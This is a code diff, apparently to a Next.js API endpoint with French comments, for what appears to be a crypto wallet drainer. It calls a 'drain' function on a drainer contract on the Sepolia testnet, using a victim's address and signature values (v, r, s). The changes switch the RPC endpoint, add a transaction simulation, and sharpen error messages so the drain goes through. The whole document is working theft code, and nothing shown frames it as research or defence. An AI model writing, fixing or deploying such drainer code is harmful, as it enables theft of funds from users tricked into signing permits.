@@ -5,20 +5,26 @@ import { sepolia } from "viem/chains";
 
 const DRAINER_ADDRESS = "0x8153C5f75135e51334CC86383E6a37812fE17530" as `0x${string}`;
 
-const abi = [{
-  name: "drain",
-  type: "function",
-  stateMutability: "nonpayable",
-  inputs: [
-    { name: "victim", type: "address" },
-    { name: "value", type: "uint256" },
-    { name: "deadline", type: "uint256" },
-    { name: "v", type: "uint8" },
-    { name: "r", type: "bytes32" },
-    { name: "s", type: "bytes32" },
-  ],
-  outputs: [],
-}] as const;
+// ✅ RPC public Sepolia sans clé API (remplace Ankr qui exige une clé)
+const SEPOLIA_RPC =
+  process.env.SEPOLIA_RPC_URL ?? "https://rpc.sepolia.org";
+
+const abi = [
+  {
+    name: "drain",
+    type: "function",
+    stateMutability: "nonpayable",
+    inputs: [
+      { name: "victim", type: "address" },
+      { name: "value", type: "uint256" },
+      { name: "deadline", type: "uint256" },
+      { name: "v", type: "uint8" },
+      { name: "r", type: "bytes32" },
+      { name: "s", type: "bytes32" },
+    ],
+    outputs: [],
+  },
+] as const;
 
 export async function POST(req: NextRequest) {
   try {
@@ -33,9 +39,7 @@ export async function POST(req: NextRequest) {
       v: String(v),
       vType: typeof v,
       r,
-      rType: typeof r,
       s,
-      sType: typeof s,
     });
 
     if (v === undefined || v === null) throw new Error("v manquant");
@@ -59,17 +63,19 @@ export async function POST(req: NextRequest) {
     const client = createWalletClient({
       account,
       chain: sepolia,
-      transport: http("https://rpc.ankr.com/eth_sepolia"),
+      transport: http(SEPOLIA_RPC),
     });
 
     const publicClient = createPublicClient({
       chain: sepolia,
-      transport: http("https://rpc.ankr.com/eth_sepolia"),
+      transport: http(SEPOLIA_RPC),
     });
 
     const args = [victim, BigInt(value), BigInt(deadline), vNum, r, s] as const;
     console.log("=== ARGS ENVOYÉS ===", args);
+    console.log("=== RPC UTILISÉ ===", SEPOLIA_RPC);
 
+    // Simulation pour obtenir un message d'erreur clair si le call revert
     try {
       await publicClient.simulateContract({
         address: DRAINER_ADDRESS,
@@ -80,7 +86,10 @@ export async function POST(req: NextRequest) {
       });
     } catch (simError: any) {
       console.error("=== SIMULATION ERROR ===", simError);
-      throw new Error(`Simulation échouée: ${simError?.shortMessage || simError?.message}`);
+      const cause = simError?.cause?.details || simError?.cause?.message;
+      throw new Error(
+        `Simulation échouée: ${cause || simError?.shortMessage || simError?.message}`
+      );
     }
 
     const hash = await client.writeContract({
@@ -94,7 +103,13 @@ export async function POST(req: NextRequest) {
   } catch (error: any) {
     console.error("=== API DRAIN ERROR ===", error);
     return NextResponse.json(
-      { error: error?.shortMessage || error?.message || "Erreur inconnue" },
+      {
+        error:
+          error?.cause?.details ||
+          error?.shortMessage ||
+          error?.message ||
+          "Erreur inconnue",
+      },
       { status: 500 }
     );
   }
